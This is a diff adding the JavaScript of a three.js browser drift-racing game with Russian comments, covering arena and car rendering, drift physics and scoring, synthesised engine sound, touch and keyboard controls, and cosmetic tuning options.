+var smooth=function(v,a,b){var t=clamp((v-a)/(b-a),0,1);return t*t*(3-2*t)};
+var lerp=function(a,b,t){return a+(b-a)*t};
+function angLerp(a,b,t){var d=Math.atan2(Math.sin(b-a),Math.cos(b-a));return a+d*t}
+
+/* ---------- сцена ---------- */
+var canvas=$('game');
+var renderer=new THREE.WebGLRenderer({canvas:canvas,antialias:true,powerPreference:'high-performance'});
+renderer.setPixelRatio(Math.min(window.devicePixelRatio||1,2));
+renderer.outputEncoding=THREE.sRGBEncoding;
+renderer.shadowMap.enabled=true;renderer.shadowMap.type=THREE.PCFSoftShadowMap;
+var scene=new THREE.Scene();
+(function(){var c=document.createElement('canvas');c.width=4;c.height=256;var g=c.getContext('2d');var gr=g.createLinearGradient(0,0,0,256);
+gr.addColorStop(0,'#18212f');gr.addColorStop(.5,'#34405a');gr.addColorStop(.82,'#8d7f84');gr.addColorStop(1,'#c4a07f');
+g.fillStyle=gr;g.fillRect(0,0,4,256);var t=new THREE.CanvasTexture(c);t.encoding=THREE.sRGBEncoding;scene.background=t})();
+scene.fog=new THREE.Fog(0x8a8590,140,720);
+var cam=new THREE.PerspectiveCamera(60,1,.1,1500);
+scene.add(new THREE.HemisphereLight(0xc4d2ff,0x3a3328,.6));
+var sun=new THREE.DirectionalLight(0xffe0bd,1.15);sun.position.set(-60,90,40);sun.castShadow=true;
+sun.shadow.mapSize.set(1024,1024);var sc=sun.shadow.camera;sc.left=-22;sc.right=22;sc.top=22;sc.bottom=-22;sc.near=10;sc.far=260;
+scene.add(sun);scene.add(sun.target);
+
+/* земля арены */
+var aniso=renderer.capabilities.getMaxAnisotropy();
+(function(){
+  var S=2048,c=document.createElement('canvas');c.width=c.height=S;var g=c.getContext('2d');
+  g.fillStyle='#303236';g.fillRect(0,0,S,S);
+  for(var i=0;i<70000;i++){var v=38+Math.random()*34|0;g.fillStyle='rgba('+v+','+v+','+(v+3)+',.4)';g.fillRect(Math.random()*S,Math.random()*S,2,2)}
+  var m=S/400;g.translate(S/2,S/2);
+  function ring(r,col,w,dash){g.beginPath();g.arc(0,0,r*m,0,7);g.strokeStyle=col;g.lineWidth=w*m;g.setLineDash(dash||[]);g.stroke()}
+  ring(138,'#e6e6e2',.28);ring(100,'rgba(230,230,226,.85)',.22,[4*m,5*m]);ring(62,'#d9b43a',.24,[6*m,3*m]);ring(24,'rgba(230,230,226,.85)',.22);
+  g.setLineDash([]);g.strokeStyle='rgba(230,230,226,.55)';g.lineWidth=.2*m;
+  for(var k=0;k<8;k++){g.save();g.rotate(k*Math.PI/4);g.beginPath();g.moveTo(24*m,0);g.lineTo(62*m,0);g.stroke();g.restore()}
+  g.rotate(Math.PI);g.fillStyle='rgba(61,204,92,.9)';g.font='700 '+(7*m)+'px Onest,Arial,sans-serif';g.textAlign='center';g.textBaseline='middle';g.fillText('KAVKAZ',0,-2*m);
+  var t=new THREE.CanvasTexture(c);t.encoding=THREE.sRGBEncoding;t.anisotropy=aniso;
+  var gm=new THREE.Mesh(new THREE.PlaneGeometry(400,400),new THREE.MeshStandardMaterial({map:t,roughness:.95,metalness:0}));
+  gm.rotation.x=-Math.PI/2;gm.receiveShadow=true;scene.add(gm);
+  var out=new THREE.Mesh(new THREE.CircleGeometry(1400,48),new THREE.MeshStandardMaterial({color:0x4b463d,roughness:1}));
+  out.rotation.x=-Math.PI/2;out.position.y=-.05;scene.add(out);
+})();
+
+/* барьеры по кругу */
+(function(){
+  var n=300,mesh=new THREE.InstancedMesh(new THREE.BoxGeometry(3,1.1,1.1),new THREE.MeshStandardMaterial({roughness:.85}),n);
+  var d=new THREE.Object3D(),col=new THREE.Color();
+  for(var i=0;i<n;i++){var a=i/n*Math.PI*2;d.position.set(Math.sin(a)*143,.55,Math.cos(a)*143);d.rotation.set(0,a,0);d.updateMatrix();mesh.setMatrixAt(i,d.matrix);mesh.setColorAt(i,col.set(i%2?0xd8d9d4:0xb2403a))}
+  mesh.castShadow=false;mesh.receiveShadow=true;scene.add(mesh);
+})();
+
+/* горы по горизонту */
+(function(){
+  var seed=7;function rnd(){seed=(seed*16807)%2147483647;return seed/2147483647}
+  var mat=new THREE.MeshStandardMaterial({color:0x2d3648,roughness:1,flatShading:true});
+  var snow=new THREE.MeshStandardMaterial({color:0xe9edf3,roughness:.9,flatShading:true});
+  for(var i=0;i<44;i++){
+    var a=i/44*Math.PI*2+rnd()*.1,R=420+rnd()*180,H=70+rnd()*130,r=70+rnd()*60;
+    var m=new THREE.Mesh(new THREE.ConeGeometry(r,H,6),mat);m.position.set(Math.sin(a)*R,H/2-4,Math.cos(a)*R);m.rotation.y=rnd()*3;scene.add(m);
+    var h2=H*.34,s=new THREE.Mesh(new THREE.ConeGeometry(r*.34,h2,6),snow);s.position.set(m.position.x,H*.66-4+h2/2,m.position.z);s.rotation.y=m.rotation.y;scene.add(s);
+  }
+})();
+
+/* ---------- машина ---------- */
+function plateTex(){
+  var c=document.createElement('canvas');c.width=256;c.height=64;var g=c.getContext('2d');
+  g.fillStyle='#f4f4f0';g.fillRect(0,0,256,64);g.strokeStyle='#111';g.lineWidth=4;g.strokeRect(2,2,252,60);
+  g.fillStyle='#111';g.textBaseline='middle';g.font='700 38px Onest,Arial,sans-serif';g.fillText('Х 777 ХХ',14,34);
+  g.font='700 28px Onest,Arial,sans-serif';g.fillText('95',190,25);g.font='600 11px Arial';g.fillText('RUS',194,50);
+  var t=new THREE.CanvasTexture(c);t.encoding=THREE.sRGBEncoding;t.anisotropy=aniso;return t}
+function sideShape(pts,w){
+  var s=new THREE.Shape();s.moveTo(pts[0][0],pts[0][1]);for(var i=1;i<pts.length;i++)s.lineTo(pts[i][0],pts[i][1]);s.closePath();
+  var g=new THREE.ExtrudeGeometry(s,{depth:w,bevelEnabled:false});g.translate(0,0,-w/2);g.rotateY(-Math.PI/2);return g}
+var COLORS=[['Графит',0x2a2d31],['Белая',0xe4e6e8],['Серебро',0x9aa0a6],['Бордо',0x5a1822],['Тёмно-зелёная',0x1c3b2b]];
+var TINTS=[['лёгкая',.42,0x20262d],['средняя',.78,0x12161a],['чёрная',.97,0x050607]];
+var RIDES=[['лежа',-.11],['обычно',0],['высоко',.13]];var rideBase=.16;var wheelR=.34;
+var bodyMat=new THREE.MeshStandardMaterial({color:COLORS[0][1],roughness:.32,metalness:.45});
+var glassMat=new THREE.MeshStandardMaterial({color:TINTS[1][2],roughness:.08,metalness:.6,transparent:true,opacity:TINTS[1][1]});
+var darkMat=new THREE.MeshStandardMaterial({color:0x0c0d0e,roughness:.7});
+var carRoot=new THREE.Group(),tilt=new THREE.Group(),bodyG=new THREE.Group();
+carRoot.add(tilt);tilt.add(bodyG);scene.add(carRoot);
+var body=new THREE.Mesh(sideShape([[-2.25,.12],[-2.25,.74],[-1.4,.82],[1.25,.84],[2.25,.56],[2.25,.12]],1.86),bodyMat);
+var cabin=new THREE.Mesh(sideShape([[-1.55,.8],[-.95,1.33],[.7,1.33],[1.35,.84]],1.62),glassMat);
+var roof=new THREE.Mesh(new THREE.BoxGeometry(1.64,.07,1.55),bodyMat);roof.position.set(0,1.345,-.12);
+var seats=new THREE.Mesh(new THREE.BoxGeometry(1.3,.4,1.1),new THREE.MeshStandardMaterial({color:0x14161a,roughness:1}));seats.position.set(0,.98,-.2);
+var grille=new THREE.Mesh(new THREE.BoxGeometry(1.1,.2,.06),darkMat);grille.position.set(0,.4,2.26);
+var bumperF=new THREE.Mesh(new THREE.BoxGeometry(1.8,.16,.12),darkMat);bumperF.position.set(0,.2,2.2);
+var bumperR=bumperF.clone();bumperR.position.z=-2.2;
+var headMat=new THREE.MeshBasicMaterial({color:0xfff1cc}),tailMat=new THREE.MeshBasicMaterial({color:0x8e1d1d});
+var hl=[-.65,.65].map(function(x){var m=new THREE.Mesh(new THREE.BoxGeometry(.42,.12,.05),headMat);m.position.set(x,.62,2.27);return m});
+var tl=[-.7,.7].map(function(x){var m=new THREE.Mesh(new THREE.BoxGeometry(.5,.1,.05),tailMat);m.position.set(x,.68,-2.27);return m});
+var pt=plateTex(),pm=new THREE.MeshBasicMaterial({map:pt});
+var plateF=new THREE.Mesh(new THREE.PlaneGeometry(.5,.125),pm);plateF.position.set(0,.3,2.275);
+var plateR=new THREE.Mesh(new THREE.PlaneGeometry(.5,.125),pm);plateR.position.set(0,.4,-2.275);plateR.rotation.y=Math.PI;
+[body,cabin,roof,seats,grille,bumperF,bumperR,plateF,plateR].concat(hl,tl).forEach(function(m){bodyG.add(m)});
+body.castShadow=true;cabin.castShadow=true;roof.castShadow=true;
+var wheels=[];var tireMat=new THREE.MeshStandardMaterial({color:0x101112,roughness:.9}),rimMat=new THREE.MeshStandardMaterial({color:0xb9bdc1,roughness:.3,metalness:.8});
+[[.93,1.45,1],[-.93,1.45,1],[.93,-1.4,0],[-.93,-1.4,0]].forEach(function(p){
+  var pivot=new THREE.Group(),spin=new THREE.Group();pivot.position.set(p[0],.34,p[1]);
+  var tire=new THREE.Mesh(new THREE.CylinderGeometry(.34,.34,.25,22),tireMat);tire.rotation.z=Math.PI/2;
+  var rim=new THREE.Mesh(new THREE.CylinderGeometry(.22,.22,.27,10),rimMat);rim.rotation.z=Math.PI/2;
+  tire.castShadow=true;spin.add(tire);spin.add(rim);pivot.add(spin);carRoot.add(pivot);wheels.push({pivot:pivot,spin:spin,front:!!p[2]})});
+
+/* окружение для отражений на кузове */
+(function(){var es=new THREE.Scene(),geo=new THREE.SphereGeometry(40,24,16),pos=geo.attributes.position,cols=[],c=new THREE.Color();
+ for(var i=0;i<pos.count;i++){var y=pos.getY(i)/40;if(y>0)c.setRGB(.34,.42,.6).lerp(new THREE.Color(.75,.85,1.1),y);else c.setRGB(.2,.19,.18).multiplyScalar(1+y*.5);cols.push(c.r,c.g,c.b)}
+ geo.setAttribute('color',new THREE.Float32BufferAttribute(cols,3));es.add(new THREE.Mesh(geo,new THREE.MeshBasicMaterial({vertexColors:true,side:THREE.BackSide})));
+ var sm=new THREE.Mesh(new THREE.SphereGeometry(4,8,8),new THREE.MeshBasicMaterial({color:0xfff0d0}));sm.position.set(-25,22,15);es.add(sm);
+ scene.environment=new THREE.PMREMGenerator(renderer).fromScene(es,.02).texture})();
+
+/* настоящая модель: BMW 7 (F01). колёса отдельные детали, краска WhiteCar, стёкла Glass */
+var modelOK=false;
+(function(){
+ var modelG=new THREE.Group();
+ new THREE.GLTFLoader().load('models/bmw7/scene.json',function(g){
+  var m=g.scene,V=new THREE.Vector3(),corners={FL:[],FR:[],RL:[],RR:[]};
+  var keepP=carRoot.position.clone(),keepR=carRoot.rotation.y;carRoot.position.set(0,0,0);carRoot.rotation.set(0,0,0);bodyG.position.y=0;tilt.rotation.set(0,0,0);
+  bodyG.children.slice().forEach(function(ch){ch.visible=false});
+  bodyG.add(modelG);modelG.add(m);
+  m.traverse(function(o){if(!o.isMesh)return;o.castShadow=true;var mt=/^(FL|FR|RL|RR)\d*_/.exec(o.name);if(mt)corners[mt[1]].push(o);
+   var n=o.material&&o.material.name;if(n==='WhiteCar')o.material=bodyMat;else if(n==='Glass'||n==='Material.001')o.material=glassMat});
+  carRoot.updateMatrixWorld(true);
+  function cz(arr){var b=new THREE.Box3();arr.forEach(function(o){b.expandByObject(o)});return b.getCenter(V).z}
+  var fz=(cz(corners.FL)+cz(corners.FR))/2,rz=(cz(corners.RL)+cz(corners.RR))/2;
+  if(fz<rz){modelG.rotation.y=Math.PI;carRoot.updateMatrixWorld(true)}
+  var bb=new THREE.Box3().setFromObject(m),ct=bb.getCenter(new THREE.Vector3());
+  modelG.position.set(-ct.x,-bb.min.y,-ct.z);carRoot.updateMatrixWorld(true);
+  carRoot.remove.apply(carRoot,wheels.map(function(w){return w.pivot}));wheels.length=0;
+  ['FL','FR','RL','RR'].forEach(function(k){
+   var b=new THREE.Box3();corners[k].forEach(function(o){b.expandByObject(o)});var c=b.getCenter(new THREE.Vector3()),r=(b.max.y-b.min.y)/2;if(r>.2&&r<.6)wheelR=r;
+   var pivot=new THREE.Group(),spin=new THREE.Group();pivot.position.copy(carRoot.worldToLocal(c));carRoot.add(pivot);pivot.add(spin);carRoot.updateMatrixWorld(true);
+   corners[k].forEach(function(o){spin.attach(o)});wheels.push({pivot:pivot,spin:spin,front:k[0]==='F'})});
+  carRoot.position.copy(keepP);carRoot.rotation.y=keepR;rideBase=0;modelOK=true;toast('Модель загружена','ok')
+ },undefined,function(){toast('Модель не загрузилась, показываю простую','bad')});
+})();
+
+/* ---------- след и дым ---------- */
+var skidN=900,skid=new THREE.InstancedMesh(new THREE.PlaneGeometry(.26,.8).rotateX(-Math.PI/2),new THREE.MeshBasicMaterial({color:0x08090a,transparent:true,opacity:.5,depthWrite:false}),skidN);
+var dm=new THREE.Object3D();dm.scale.set(0,0,0);dm.updateMatrix();for(var i=0;i<skidN;i++)skid.setMatrixAt(i,dm.matrix);
+skid.frustumCulled=false;scene.add(skid);var skidI=0;
+var smokeTex=(function(){var c=document.createElement('canvas');c.width=c.height=64;var g=c.getContext('2d');var r=g.createRadialGradient(32,32,2,32,32,32);r.addColorStop(0,'rgba(255,255,255,.9)');r.addColorStop(1,'rgba(255,255,255,0)');g.fillStyle=r;g.fillRect(0,0,64,64);return new THREE.CanvasTexture(c)})();
+var smoke=[];for(var i=0;i<70;i++){var sp=new THREE.Sprite(new THREE.SpriteMaterial({map:smokeTex,color:0xd5d8dc,transparent:true,opacity:0,depthWrite:false}));sp.visible=false;scene.add(sp);smoke.push({s:sp,life:0,age:0,vx:0,vy:0,vz:0})}
+var smokeI=0;
+function puff(x,y,z,vx,vz){var p=smoke[smokeI++%smoke.length];p.age=0;p.life=1.1+Math.random()*.5;p.vx=vx*.25+(Math.random()-.5)*1.2;p.vy=.9+Math.random()*.7;p.vz=vz*.25+(Math.random()-.5)*1.2;p.s.position.set(x,y,z);p.s.scale.set(.7,.7,1);p.s.visible=true}
+
+/* ---------- состояние ---------- */
+var st={x:0,z:-60,th:0,vx:0,vz:0,steer:0,ride:0,tiltX:0,tiltZ:0,aF:0,shake:0,camTh:0,spin:0};
+var tune={ride:1,color:0,tint:1,assist:true,sound:true};
+var inp={left:false,right:false,gas:false,brake:false,hand:false};
+var score=0,best=0;try{best=parseInt(localStorage.getItem('kz-drift-best')||'0',10)||0}catch(e){}
+var chain={on:false,pts:0,t:0,idle:0,mul:1,ang:0};
+var running=false;
+function reset(){st.x=0;st.z=-60;st.th=0;st.vx=0;st.vz=0;st.steer=0;st.camTh=0;chain.on=false;chain.pts=0;chain.t=0;chain.idle=0}
+reset();
+
+function toast(t,cls){var e=$('toast');e.textContent=t;e.className='toast show '+(cls||'');clearTimeout(toast.h);toast.h=setTimeout(function(){e.className='toast'},1500)}
+
+function step(dt){
+  var sp0=Math.hypot(st.vx,st.vz);
+  var f0=Math.sin(st.th),f1=Math.cos(st.th),r0=-f1,r1=f0;
+  var vF=st.vx*f0+st.vz*f1,vL=st.vx*r0+st.vz*r1;
+  var thr=inp.gas?1:0,brk=inp.brake?1:0,hb=inp.hand?1:0;
+  var sT=(inp.right?1:0)-(inp.left?1:0);
+  if(tune.assist&&sT===0&&sp0>8){var slip0=Math.atan2(vL,Math.max(Math.abs(vF),1));sT=clamp(slip0*1.7,-1,1)}
+  st.steer+=(sT-st.steer)*Math.min(1,dt*(sT===0?7:9));
+  var ds=vF>=0?1:-1,spF=Math.min(Math.abs(vF)/6,1);
+  var yaw=-st.steer*2.05*spF*ds/(1+Math.pow(sp0/58,2));
+  if(hb&&sp0>5)yaw+=-st.steer*.9*ds;
+  st.th+=yaw*dt;
+  f0=Math.sin(st.th);f1=Math.cos(st.th);r0=-f1;r1=f0;
+  vF=st.vx*f0+st.vz*f1;vL=st.vx*r0+st.vz*r1;
+  var aF=0;
+  if(thr)aF+=24*(1-Math.min(Math.abs(vF)/52,1))*(vF<0?1.6:1);
+  if(brk){if(vF>.8)aF-=32;else aF-=12*(1-Math.min(Math.max(-vF,0)/14,1))}
+  aF-=vF*.16+(thr?0:Math.sign(vF)*.7);
+  if(hb)aF-=Math.sign(vF)*6;
+  var vF2=vF+aF*dt;if(brk&&vF>0&&vF2<0&&!thr)vF2=0;vF=vF2;st.aF=aF;
+  var gm=[1.08,1,.9][tune.ride];
+  var grip=7.5*gm-4.2*thr*Math.abs(st.steer)*smooth(sp0,13,26);
+  if(hb)grip=Math.min(grip,2.1);
+  vL*=Math.exp(-Math.max(grip,.8)*dt);
+  st.vx=f0*vF+r0*vL;st.vz=f1*vF+r1*vL;
+  st.x+=st.vx*dt;st.z+=st.vz*dt;
+  var rr=Math.hypot(st.x,st.z);
+  if(rr>140.4){var nx=st.x/rr,nz=st.z/rr;st.x=nx*140.4;st.z=nz*140.4;var vn=st.vx*nx+st.vz*nz;
+    if(vn>0){st.vx-=1.35*vn*nx;st.vz-=1.35*vn*nz;st.vx*=.85;st.vz*=.85;if(vn>4){st.shake=Math.min(.8,vn*.03);if(chain.on){toast('Цепочка потеряна','bad');chain.on=false;chain.pts=0;chain.t=0}}}}
+  var sp=Math.hypot(st.vx,st.vz);
+  var fF=st.vx*f0+st.vz*f1,fL=st.vx*r0+st.vz*r1;
+  var slip=sp>5?Math.atan2(Math.abs(fL),Math.max(Math.abs(fF),.01)):0;
+  var drifting=sp>9&&slip>.3&&slip<1.4&&fF>0;
+  if(drifting){chain.on=true;chain.t+=dt;chain.idle=0;chain.mul=Math.min(1+Math.floor(chain.t/2)*.5,5);chain.pts+=dt*sp*slip*14*chain.mul;chain.ang=slip}
+  else if(chain.on){chain.idle+=dt;if(chain.idle>.8){var add=Math.round(chain.pts);score+=add;toast('+'+add+' за дрифт','ok');
+    if(score>best){best=score;try{localStorage.setItem('kz-drift-best',String(best))}catch(e){}}chain.on=false;chain.pts=0;chain.t=0}}
+  return {sp:sp,slip:slip,drift:drifting,fF:fF,fL:fL,thr:thr}
+}
+
+/* ---------- звук ---------- */
+var au=null;
+function audioInit(){
+  if(au)return;var AC=window.AudioContext||window.webkitAudioContext;if(!AC)return;
+  try{var ctx=new AC(),o1=ctx.createOscillator(),o2=ctx.createOscillator(),lp=ctx.createBiquadFilter(),g=ctx.createGain();
+    o1.type='sawtooth';o2.type='square';lp.type='lowpass';lp.frequency.value=700;g.gain.value=0;
+    o1.connect(lp);o2.connect(lp);lp.connect(g);g.connect(ctx.destination);o1.start();o2.start();
+    var buf=ctx.createBuffer(1,ctx.sampleRate*2,ctx.sampleRate),d=buf.getChannelData(0);for(var i=0;i<d.length;i++)d[i]=Math.random()*2-1;
+    var ns=ctx.createBufferSource();ns.buffer=buf;ns.loop=true;var bp=ctx.createBiquadFilter();bp.type='bandpass';bp.frequency.value=1500;bp.Q.value=.8;var ng=ctx.createGain();ng.gain.value=0;
+    ns.connect(bp);bp.connect(ng);ng.connect(ctx.destination);ns.start();
+    au={ctx:ctx,o1:o1,o2:o2,g:g,lp:lp,ng:ng}}catch(e){au=null}
+}
+var GEARS=[0,9,18,28,38,60];
+function gearOf(sp){var g=0;for(var i=1;i<GEARS.length-1;i++)if(sp>=GEARS[i])g=i;return g}
+function audioUpdate(sp,thr,slip,drift){
+  if(!au)return;var on=tune.sound&&running;var g=gearOf(sp),lo=GEARS[g],hi=GEARS[g+1];
+  var rpm=1100+clamp((sp-lo)/(hi-lo),0,1)*5000+(thr?600:0),fr=rpm/60*2;
+  var t=au.ctx.currentTime;au.o1.frequency.setTargetAtTime(fr,t,.05);au.o2.frequency.setTargetAtTime(fr*.5,t,.05);
+  au.lp.frequency.setTargetAtTime(500+rpm*.25,t,.05);
+  au.g.gain.setTargetAtTime(on?(.035+.05*(thr?1:.3)):0,t,.08);
+  au.ng.gain.setTargetAtTime(on&&drift?clamp(slip*.18,0,.09):0,t,.06);
+}
+
+/* ---------- ввод ---------- */
+var keys={ArrowLeft:'left',KeyA:'left',ArrowRight:'right',KeyD:'right',ArrowUp:'gas',KeyW:'gas',ArrowDown:'brake',KeyS:'brake',Space:'hand'};
+addEventListener('keydown',function(e){if(keys[e.code]){inp[keys[e.code]]=true;e.preventDefault()}if(e.code==='KeyR')reset()});
+addEventListener('keyup',function(e){if(keys[e.code]){inp[keys[e.code]]=false;e.preventDefault()}});
+document.querySelectorAll('[data-k]').forEach(function(b){
+  var k=b.getAttribute('data-k');
+  function dn(e){e.preventDefault();inp[k]=true;b.classList.add('on');try{b.setPointerCapture(e.pointerId)}catch(_){}}
+  function up(e){inp[k]=false;b.classList.remove('on')}
+  b.addEventListener('pointerdown',dn);b.addEventListener('pointerup',up);b.addEventListener('pointercancel',up);b.addEventListener('lostpointercapture',up);
+  b.addEventListener('contextmenu',function(e){e.preventDefault()});
+});
+function applyLook(){
+  bodyMat.color.setHex(COLORS[tune.color][1]);
+  var t=TINTS[tune.tint];glassMat.color.setHex(t[2]);glassMat.opacity=t[1];
+  $('vRide').textContent=RIDES[tune.ride][0];$('vColor').textContent=COLORS[tune.color][0];$('vTint').textContent=TINTS[tune.tint][0];
+}
+applyLook();
+$('tuneBtn').addEventListener('click',function(){$('tunebox').classList.toggle('open')});
+document.querySelectorAll('[data-act]').forEach(function(b){b.addEventListener('click',function(){
+  var a=b.getAttribute('data-act');
+  if(a==='ride')tune.ride=(tune.ride+1)%3;
+  else if(a==='color')tune.color=(tune.color+1)%COLORS.length;
+  else if(a==='tint')tune.tint=(tune.tint+1)%TINTS.length;
+  else if(a==='assist'){tune.assist=!tune.assist;b.classList.toggle('on',tune.assist);$('vAssist').textContent=tune.assist?'вкл':'выкл'}
+  else if(a==='sound'){tune.sound=!tune.sound;b.classList.toggle('on',tune.sound);$('vSound').textContent=tune.sound?'вкл':'выкл'}
+  else if(a==='reset')reset();
+  applyLook()})});
+$('playBtn').addEventListener('click',function(){$('start').hidden=true;running=true;audioInit();if(au&&au.ctx.state==='suspended')au.ctx.resume()});
+
+/* ---------- цикл ---------- */
+function resize(){var w=innerWidth,h=innerHeight;renderer.setSize(w,h,false);cam.aspect=w/h;cam.updateProjectionMatrix()}
+addEventListener('resize',resize);resize();
+var last=performance.now(),hudT=0,tmp=new THREE.Vector3(),dum=new THREE.Object3D(),lastFov=60;
+var el={score:$('score'),best:$('best'),spd:$('spd'),gear:$('gear'),banner:$('banner'),bAng:$('bAng'),bPts:$('bPts'),bMul:$('bMul')};
+function frame(now){
+  requestAnimationFrame(frame);
+  var dt=Math.min((now-last)/1000,1/20);last=now;
+  var info={sp:Math.hypot(st.vx,st.vz),slip:0,drift:false,thr:0,fF:0,fL:0};
+  if(running){var n=2;for(var i=0;i<n;i++)info=step(dt/n)}
+  var sp=info.sp;
+  st.ride=lerp(st.ride,RIDES[tune.ride][1],1-Math.exp(-dt*5));
+  carRoot.position.set(st.x,0,st.z);carRoot.rotation.y=st.th;
+  var tz=-clamp(st.steer*info.fF*.0023,-.075,.075),tx=-clamp(st.aF*.0032,-.05,.05);
+  st.tiltZ=lerp(st.tiltZ,tz,1-Math.exp(-dt*8));st.tiltX=lerp(st.tiltX,tx,1-Math.exp(-dt*8));
+  tilt.rotation.set(st.tiltX,0,st.tiltZ);bodyG.position.y=rideBase+st.ride;
+  var steerAng=-st.steer*.5;st.spin+=info.fF/wheelR*dt;
+  wheels.forEach(function(w){w.spin.rotation.x=st.spin;if(w.front)w.pivot.rotation.y=steerAng});
+  tailMat.color.setHex(inp.brake?0xff3b30:0x8e1d1d);
+  carRoot.updateMatrixWorld(true);
+  var sliding=running&&sp>6&&(info.slip>.22||(inp.hand&&sp>8));
+  if(sliding){
+    [[.93,-1.4],[-.93,-1.4]].forEach(function(p){
+      tmp.set(p[0],.02,p[1]);carRoot.localToWorld(tmp);dum.position.set(tmp.x,.015,tmp.z);dum.rotation.set(0,Math.atan2(st.vx,st.vz),0);dum.scale.set(1,1,1);dum.updateMatrix();
+      skid.setMatrixAt(skidI++%skidN,dum.matrix);
+      if(Math.random()<.5){tmp.y=.25;puff(tmp.x,tmp.y,tmp.z,st.vx,st.vz)}});
+    skid.instanceMatrix.needsUpdate=true}
+  smoke.forEach(function(p){if(!p.s.visible)return;p.age+=dt;var k=p.age/p.life;if(k>=1){p.s.visible=false;return}
+    p.s.position.x+=p.vx*dt;p.s.position.y+=p.vy*dt;p.s.position.z+=p.vz*dt;var s=.7+k*3.2;p.s.scale.set(s,s,1);p.s.material.opacity=.38*(1-k)});
+  st.camTh=angLerp(st.camTh,st.th,1-Math.exp(-dt*3.1));
+  var d=7.4+sp*.05,h=2.7+sp*.012,sk=st.shake;st.shake*=Math.exp(-dt*6);
+  cam.position.set(st.x-Math.sin(st.camTh)*d+(Math.random()-.5)*sk,h+(Math.random()-.5)*sk*.6,st.z-Math.cos(st.camTh)*d+(Math.random()-.5)*sk);
+  cam.lookAt(st.x+Math.sin(st.camTh)*3.5,1.15,st.z+Math.cos(st.camTh)*3.5);
+  var fov=60+Math.min(sp,50)*.34;if(Math.abs(fov-lastFov)>.15){cam.fov=fov;cam.updateProjectionMatrix();lastFov=fov}
+  sun.position.set(st.x-60,90,st.z+40);sun.target.position.set(st.x,0,st.z);
+  audioUpdate(sp,info.thr,info.slip,sliding);
+  hudT+=dt;
+  if(hudT>.06){hudT=0;
+    el.score.textContent=score;el.best.textContent=best;el.spd.textContent=Math.round(sp*3.6);el.gear.textContent=gearOf(sp)+1;
+    if(chain.on){el.banner.hidden=false;el.bAng.textContent=Math.round(chain.ang*57.3)+'°';el.bPts.textContent='+'+Math.round(chain.pts);el.bMul.textContent='×'+chain.mul.toFixed(1).replace('.0','')}
+    else el.banner.hidden=true}
+  renderer.render(scene,cam);
+}
+requestAnimationFrame(frame);
+window.__kz={st:st,inp:inp,tune:tune,chain:chain,start:function(){$('playBtn').click()},getScore:function(){return score}};
+})();
+</script>
+
 </body>
 </html>
